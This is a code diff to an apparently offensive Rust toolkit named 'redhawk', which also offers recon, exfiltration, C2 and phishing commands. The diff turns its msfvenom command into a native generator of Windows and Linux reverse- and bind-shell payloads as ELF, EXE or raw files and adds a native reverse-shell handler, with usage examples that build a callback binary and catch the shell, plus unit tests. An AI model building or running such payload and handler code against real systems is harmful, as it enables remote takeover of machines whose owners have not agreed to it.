@@ -81,7 +81,6 @@ pub fn canonical(name: &str) -> &str {
         "whois" => "recon",
         "nikto" => "web",
         "shell" => "payload",
-        "handler" => "listener",
         "svc" => "services",
         "exit" | "q" => "quit",
         "?" => "help",
@@ -118,6 +117,7 @@ fn fixed_command(name: &str) -> Option<&'static str> {
         "payload" => "payload",
         "msfvenom" => "msfvenom",
         "listener" => "listener",
+        "handler" => "handler",
         "exfil" => "exfil",
         "services" => "services",
         "profiles" => "profiles",
@@ -393,6 +393,7 @@ pub fn dispatch(tokens: &[String]) -> Result<String> {
         "payload" => payload_cmd(&mut opts),
         "msfvenom" => msfvenom(&mut opts),
         "listener" => listener(&mut opts),
+        "handler" => handler(&mut opts),
         "exfil" => exfil_cmd(&opts),
         "c2" => c2_cmd(&opts),
         other => bail!("unknown command: {other} (try `redhawk help`)"),
@@ -405,7 +406,7 @@ fn check_options(command: &str, o: &Opts) -> Result<()> {
     if matches!(command, "help" | "version" | "quit" | "clear") {
         return Ok(());
     }
-    let host_cmd = matches!(command, "payload" | "msfvenom" | "listener" | "c2");
+    let host_cmd = matches!(command, "payload" | "msfvenom" | "listener" | "handler" | "c2");
     let scan_cmd = matches!(command, "ports" | "scan");
     let json_cmd = matches!(command, "ports" | "scan" | "recon" | "web");
     let mut bad: Vec<&str> = Vec::new();
@@ -450,6 +451,13 @@ fn check_options(command: &str, o: &Opts) -> Result<()> {
     }
     if o.decrypt && command != "exfil" {
         bad.push("-d");
+    }
+    let output_cmd = matches!(
+        command,
+        "ports" | "scan" | "recon" | "web" | "payload" | "msfvenom" | "listener" | "exfil"
+    );
+    if o.output.is_some() && !output_cmd {
+        bad.push("-o");
     }
     if o.json && !json_cmd {
         bad.push("-j");
@@ -729,22 +737,80 @@ fn payload_cmd(opts: &mut Opts) -> Result<String> {
     emit(opts, text)
 }
 
+/// Like `shell_target`, but for msfvenom: bind payloads do not need an lhost,
+/// and positional args are `<lhost> <lport>` (or just `<lport>` for bind).
+fn msf_target(opts: &mut Opts, bind: bool, usage: &str) -> Result<(String, u16)> {
+    let mut lhost = opts.lhost.clone();
+    let mut lport = opts.lport;
+    if lhost.is_none() && lport.is_none() && opts.args.len() >= 2 {
+        lhost = Some(opts.args.remove(0));
+    }
+    if lport.is_none() && !opts.args.is_empty() {
+        lport = Some(
+            opts.args
+                .remove(0)
+                .parse()
+                .context("lport must be a number")?,
+        );
+    }
+    if lhost.is_none() && !opts.args.is_empty() {
+        lhost = Some(opts.args.remove(0));
+    }
+    let lport = lport.ok_or_else(|| anyhow!("{usage}"))?;
+    if lport == 0 {
+        bail!("lport must be 1-65535");
+    }
+    let lhost = match lhost {
+        Some(h) => h,
+        None if bind => "0.0.0.0".to_string(),
+        None => bail!("{usage}"),
+    };
+    Ok((lhost, lport))
+}
+
 fn msfvenom(opts: &mut Opts) -> Result<String> {
-    let usage = "usage: redhawk msfvenom -l <lhost> -P <lport> [-p payload] [-F format] [-o file]";
+    let usage = "usage: redhawk msfvenom -l <lhost> -P <lport> [-p payload] [-F format] -o <file>   (-l omitted for bind payloads; -o required for raw/elf/exe)";
+    let name = opts
+        .payload
+        .clone()
+        .unwrap_or_else(|| redhawk_msf::DEFAULT_PAYLOAD.to_string());
+    let (lhost, lport) = msf_target(opts, redhawk_msf::is_bind(&name), usage)?;
+    let fmt = opts
+        .format
+        .clone()
+        .unwrap_or_else(|| redhawk_msf::default_format(&name).to_string())
+        .to_ascii_lowercase();
+    match redhawk_msf::build(&name, &lhost, lport, Some(&fmt))? {
+        redhawk_msf::Output::Binary(bytes) => {
+            let path = opts.output.clone().ok_or_else(|| {
+                anyhow!("-o <file> is required for binary format {fmt} (use a text format such as -F c to print)")
+            })?;
+            std::fs::write(&path, &bytes).with_context(|| format!("write {path}"))?;
+            store::append_history(
+                "msfvenom",
+                &lhost,
+                &format!("{name} ({fmt}) -> {path} ({} bytes)", bytes.len()),
+            );
+            Ok(format!("wrote {path} ({name}, {fmt}, {} bytes)", bytes.len()))
+        }
+        redhawk_msf::Output::Text(text) => {
+            store::append_history("msfvenom", &lhost, &format!("{name} ({fmt})"));
+            emit(opts, text)
+        }
+    }
+}
+
+fn handler(opts: &mut Opts) -> Result<String> {
+    let usage = "usage: redhawk handler -l <lhost> -P <lport>";
     let (lhost, lport) = shell_target(opts, usage)?;
-    let name = opts.payload.as_deref().unwrap_or(payload::DEFAULT_MSF_PAYLOAD);
-    let format = opts.format.as_deref().unwrap_or("exe");
-    let out = opts.output.clone().unwrap_or_else(|| "payload.exe".to_string());
-    let cmd = payload::msfvenom_command(name, &lhost, lport, format, &out)?;
-    // -o names the file inside the printed command, so the report is the
-    // command itself rather than a write.
-    Ok(cmd)
+    redhawk_msf::run_handler(&lhost, lport)?;
+    Ok(String::new())
 }
 
 fn listener(opts: &mut Opts) -> Result<String> {
     let usage = "usage: redhawk listener -l <lhost> -P <lport> [-p payload] [-o file.rc]";
     let (lhost, lport) = shell_target(opts, usage)?;
-    let name = opts.payload.as_deref().unwrap_or(payload::DEFAULT_MSF_PAYLOAD);
+    let name = opts.payload.as_deref().unwrap_or(payload::DEFAULT_MSF_HANDLER);
     let script = payload::msf_handler(name, &lhost, lport)?;
     emit(opts, script)
 }
@@ -845,8 +911,9 @@ COMMANDS
   recon      whois + DNS + subdomain sweep
   web        nikto-style checks, optional directory brute-force
   payload    reverse shells
-  msfvenom   print an msfvenom command
-  listener   print a Metasploit multi/handler script
+  msfvenom   native msfvenom replacement: generate shellcode/ELF/EXE
+  listener   print a Metasploit multi/handler resource script
+  handler    native reverse-shell handler (binds and bridges to your terminal)
   exfil      gzip + AES-256-GCM bundle
   services   nmap-services lookup
   profiles   list nmap scan profiles
@@ -875,8 +942,17 @@ OUTPUT
 
 PAYLOADS AND C2
   payload <kind> -l <lhost> -P <lport> [-o file] [--obfuscate base64|reverse]
-  msfvenom -l <lhost> -P <lport> [-p payload] [-F format] [-o file]
+  msfvenom -l <lhost> -P <lport> [-p payload] [-F format] -o <file>
   listener -l <lhost> -P <lport> [-p payload] [-o file.rc]
+  handler -l <lhost> -P <lport>
+  msfvenom payloads: linux/x64/shell_reverse_tcp, linux/x64/shell_bind_tcp,
+    linux/x86/shell_reverse_tcp, linux/x86/shell_bind_tcp,
+    windows/x64/shell_reverse_tcp, windows/x64/shell_bind_tcp,
+    windows/shell_reverse_tcp, windows/shell_bind_tcp
+  msfvenom formats: raw, elf, exe (windows/x64), c, csharp, python, bash, hex, base64
+    raw/elf/exe require -o; bind payloads ignore -l; default format is exe for
+    windows/x64, raw for 32-bit windows, elf for linux
+  handler lhost must be an IP (0.0.0.0 for all interfaces); Ctrl+C stops it
   c2 [host:port] [-l host] [-P port] [-k token]
 
 CONSOLE C2
@@ -901,6 +977,8 @@ EXAMPLES
   redhawk scan -sV -sC --top 500 10.0.0.5
   redhawk web -r words.txt https://lab.local
   redhawk payload bash -l 10.0.0.5 -P 4444
+  redhawk msfvenom -l 10.0.0.5 -P 4444 -p linux/x64/shell_reverse_tcp -F elf -o shell.elf
+  redhawk handler -l 0.0.0.0 -P 4444
   redhawk phish -developer
 
   Options follow the command word; a bare target runs `ports`.
@@ -993,6 +1071,24 @@ mod tests {
         assert!(check_options("ports", &service).is_err());
         let noop = parse("ports", &toks("-sT -Pn 10.0.0.5")).unwrap();
         assert!(check_options("ports", &noop).is_ok());
+        let out = parse("handler", &toks("-l 127.0.0.1 -P 4444 -o x")).unwrap();
+        assert!(check_options("handler", &out).is_err());
+        let out = parse("msfvenom", &toks("-l 10.0.0.5 -P 4444 -o x.exe")).unwrap();
+        assert!(check_options("msfvenom", &out).is_ok());
+    }
+
+    #[test]
+    fn msf_bind_target_does_not_need_lhost() {
+        let mut o = parse("msfvenom", &toks("-p linux/x64/shell_bind_tcp -P 4444")).unwrap();
+        assert_eq!(msf_target(&mut o, true, "u").unwrap(), ("0.0.0.0".to_string(), 4444));
+        let mut o = parse("msfvenom", &toks("-p linux/x64/shell_bind_tcp 4444")).unwrap();
+        assert_eq!(msf_target(&mut o, true, "u").unwrap(), ("0.0.0.0".to_string(), 4444));
+        let mut o = parse("msfvenom", &toks("-p linux/x64/shell_reverse_tcp 10.0.0.5 4444")).unwrap();
+        assert_eq!(msf_target(&mut o, false, "u").unwrap(), ("10.0.0.5".to_string(), 4444));
+        let mut o = parse("msfvenom", &toks("-p linux/x64/shell_reverse_tcp -l 10.0.0.5 4444")).unwrap();
+        assert_eq!(msf_target(&mut o, false, "u").unwrap(), ("10.0.0.5".to_string(), 4444));
+        let mut o = parse("msfvenom", &toks("-p linux/x64/shell_reverse_tcp -P 4444")).unwrap();
+        assert!(msf_target(&mut o, false, "u").is_err());
     }
 
     #[test]
